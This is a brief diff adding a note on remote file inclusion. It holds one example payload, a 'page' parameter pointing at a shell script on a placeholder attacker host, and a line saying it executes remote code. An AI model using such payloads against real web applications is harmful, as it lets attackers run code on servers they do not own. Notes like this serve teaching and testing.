@@ -1,0 +1,6 @@
+# Remote File Inclusion
+
+?page=http://attacker.com/shell.txt
+
+Impact:
+Executes remote malicious code.
